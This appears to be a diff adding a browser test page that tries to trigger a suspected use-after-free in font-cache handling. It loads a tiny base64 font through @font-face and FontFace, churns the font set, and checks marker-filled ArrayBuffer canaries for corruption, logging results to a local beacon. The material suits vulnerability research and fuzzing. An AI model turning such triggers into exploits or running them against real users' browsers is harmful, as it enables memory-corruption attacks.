@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>v995f-mcache-main</title></head>
+<body>
+<pre id="out" style="white-space:pre-wrap;font-size:12px"></pre>
+<script>
+function qs(name, def){ var m = location.search.match(new RegExp('[?&]' + name + '=([^&]*)')); return m ? decodeURIComponent(m[1]) : def; }
+var RUN = qs('cb', '995f');
+var LOG = [];
+function bk(tag, msg){
+  var line = tag + "|" + msg;
+  LOG.push(line);
+  try {
+    var im = new Image();
+    im.src = '/beacon/' + encodeURIComponent(tag) + '?d=' + encodeURIComponent(String(msg)) + '&t=' + Date.now() + '&s=1&run=' + encodeURIComponent(RUN);
+  } catch(e) {}
+}
+function flush(){
+  var pre = document.getElementById('out');
+  if (pre) pre.textContent = LOG.join("\n");
+  document.title = "done:" + LOG.length;
+  bk("DONE", "lines=" + LOG.length);
+}
+
+var TINY_TTF = "data:font/ttf;base64,AAEAAAAKAIAAAwAgT1MvMnE2cGoAAACsAAAAXGNtYXAAAQITAAABCAAAARJnbHlmAAAAAAAAAhwAAAAEaGVhZGAdPv0AAAIgAAAANmhoZWEBygDRAAACWAAAACRobXR4AgAAAAAAAnwAAAAIbG9jYQAAAAAAAAKEAAAADG1heHAAAwAAAAACkAAAACBuYW1lvgC93wAAArAAAABScG9zdP+fADIAAAMEAAAAIAAEAQABkAAFAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAQAAAAAAAAAAAAAAAG5vbmUAQAAgACAAyP/OAAAAyAAyAAAAAQAAAAAAAAAAAAAAIAAAAAAAAQABAAAAAAAMAAABBgAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAABAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAABAAAAAQAAAAAAAF8PPPUACwEAAAAAAAAAAAAAAAAAAAAAAAAAAAAA/wD/AAAACAACAAEAAAAAAAEAAADI/84AAAEAAAAAAAEAAAEAAAAAAAAAAAAAAAAAAAACAQAAAAEAAAAAAAAAAAAAAAAAAAAAAQAAAAIAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAQANgABAAAAAAABAAcAAAABAAAAAAACAAcAAAABAAAAAAAEAAcAAAABAAAAAAAGAAcAAE1pbkZvbnRNaW5Gb250TWluRm9udE1pbkZvbnQAAAADAAAAAAAA/5wAMgAAAAAAAAAAAAAAAAAAAAAAAAAA";
+
+var CANARY_SIZES = [64, 128, 192, 256, 384, 512, 768, 1024];
+function makeCanaries(){
+  var groups = {};
+  for (var s=0; s<CANARY_SIZES.length; s++){
+    var sz = CANARY_SIZES[s];
+    var arr = [];
+    for (var i=0;i<80;i++){
+      var ab = new ArrayBuffer(sz);
+      var u8 = new Uint8Array(ab);
+      for (var j=0;j<u8.length;j++) u8[j] = 0xef;
+      // marker
+      if (u8.length>=4){ u8[0]=0xde; u8[1]=0xad; u8[2]=0xbe; u8[3]=0xef; }
+      arr.push(ab);
+    }
+    groups[sz] = arr;
+  }
+  return groups;
+}
+function checksumGroups(groups){
+  var sums = {};
+  for (var k in groups){
+    var arr = groups[k];
+    var sum = 0;
+    for (var i=0;i<arr.length;i++){
+      var u8 = new Uint8Array(arr[i]);
+      for (var j=0;j<u8.length;j++) sum = (((sum * 31) >>> 0) + u8[j]) >>> 0;
+    }
+    sums[k] = sum >>> 0;
+  }
+  return sums;
+}
+function diffSums(a,b){
+  var changed = [];
+  for (var k in a){ if (a[k] !== b[k]) changed.push(k + ":" + a[k] + "->" + b[k]); }
+  return changed;
+}
+
+var results = [];
+
+function runOne(i){
+  return new Promise(function(resolve){
+    // cleanup
+    try { var os = document.getElementById('vstyle-'+i); if (os) os.remove(); } catch(e){}
+    var groups = makeCanaries();
+    var before = checksumGroups(groups);
+
+    // victim @font-face in same document
+    var st = document.createElement('style');
+    st.id = 'vstyle-' + i;
+    st.textContent = '@font-face{font-family:"vfont'+i+'"; src:url(' + TINY_TTF + ') format("truetype"); font-weight:normal; font-style:normal;} .use'+i+'{font-family:"vfont'+i+'", monospace;}';
+    document.head.appendChild(st);
+    var use = document.createElement('span');
+    use.id = 'use-' + i;
+    use.className = 'use' + i;
+    use.textContent = 'A';
+    document.body.appendChild(use);
+
+    var faceA = new FontFace('aface'+i, 'url(' + TINY_TTF + ')', {});
+    try { document.fonts.add(faceA); } catch(e){ bk('ADD_ERR','iter='+i+' '+e); }
+
+    var cbCount = 0;
+    var cbLog = [];
+    var t0 = performance.now();
+    var finished = false;
+    function finish(reason, extra){
+      if (finished) return; finished = true;
+      var after = checksumGroups(groups);
+      var changed = diffSums(before, after);
+      var iter = {
+        i:i, reason:reason, cbCount:cbCount, faceA: faceA.status,
+        fontsSize: (document.fonts?document.fonts.size:-1),
+        canaryChangedSizes: changed,
+        canaryChanged: changed.length>0 ? 1 : 0,
+        dt: (performance.now()-t0).toFixed(1)
+      };
+      if (extra) iter.extra = extra;
+      try { document.fonts.delete(faceA); } catch(e){}
+      try { var el=document.getElementById('use-'+i); if(el) el.remove(); } catch(e){}
+      try { var ss=document.getElementById('vstyle-'+i); if(ss) ss.remove(); } catch(e){}
+      results.push(iter);
+      bk('ITER', JSON.stringify(iter));
+      resolve(iter);
+    }
+
+    var p = faceA.load();
+    p.then(function(){
+      cbCount++;
+      cbLog.push('load-then');
+      try {
+        // cache churn: add another FontFace (same data: URL) to document.fonts
+        var face2 = new FontFace('bface'+i, 'url(' + TINY_TTF + ')', {});
+        document.fonts.add(face2);
+        // try to trigger font matching/cache usage
+        try { document.body.offsetHeight; } catch(e){}
+        try { if (document.fonts && document.fonts.check) document.fonts.check('12px vfont'+i); } catch(e){}
+        try { if (document.fonts && document.fonts.ready) {} } catch(e){}
+        // add a third to increase churn
+        var face3 = new FontFace('cface'+i, 'url(' + TINY_TTF + ')', {});
+        document.fonts.add(face3);
+        try { document.body.offsetHeight; } catch(e){}
+        // cleanup added faces
+        setTimeout(function(){
+          try { document.fonts.delete(face2); } catch(e){}
+          try { document.fonts.delete(face3); } catch(e){}
+          try { document.body.offsetHeight; } catch(e){}
+          finish('loaded', {face2: face2.status, face3: face3.status, cbLog: cbLog});
+        }, 120);
+      } catch(e){
+        finish('loaded-exc', {err:String(e), cbLog: cbLog});
+      }
+    }, function(e){
+      cbCount++;
+      finish('rejected', {err:String(e)});
+    });
+
+    setTimeout(function(){ finish('timeout', {cbLog: cbLog}); }, 4000);
+  });
+}
+
+function runAll(){
+  bk('BOOT', 'v995f main dataURL-load + fonts.add churn run=' + RUN);
+  bk('INFO', 'CANARY_SIZES=' + CANARY_SIZES.join(',') + ' groups=80/size font=minimal.ttf-b64');
+  var i = 0;
+  function next(){
+    if (i >= 10){
+      var changedIters = results.filter(function(r){return r.canaryChanged;}).length;
+      var rejects = results.filter(function(r){return r.reason==='rejected';}).length;
+      var timeouts = results.filter(function(r){return r.reason==='timeout';}).length;
+      var verdict = changedIters>0 ? 'CANARY_CHANGED_POSSIBLE_PHYSICAL_UAF' : (rejects===10 ? 'NO_TRIGGER_LOAD_REJECTED' : 'NO_CANARY_CHANGE');
+      bk('SUMMARY', 'iters='+results.length+' canaryChangedIters='+changedIters+' rejects='+rejects+' timeouts='+timeouts);
+      bk('VERDICT', verdict);
+      flush();
+      return;
+    }
+    requestAnimationFrame(function(){ runOne(i).then(function(){ i++; setTimeout(next, 80); }); });
+  }
+  next();
+}
+
+runAll();
+</script>
+</body></html>
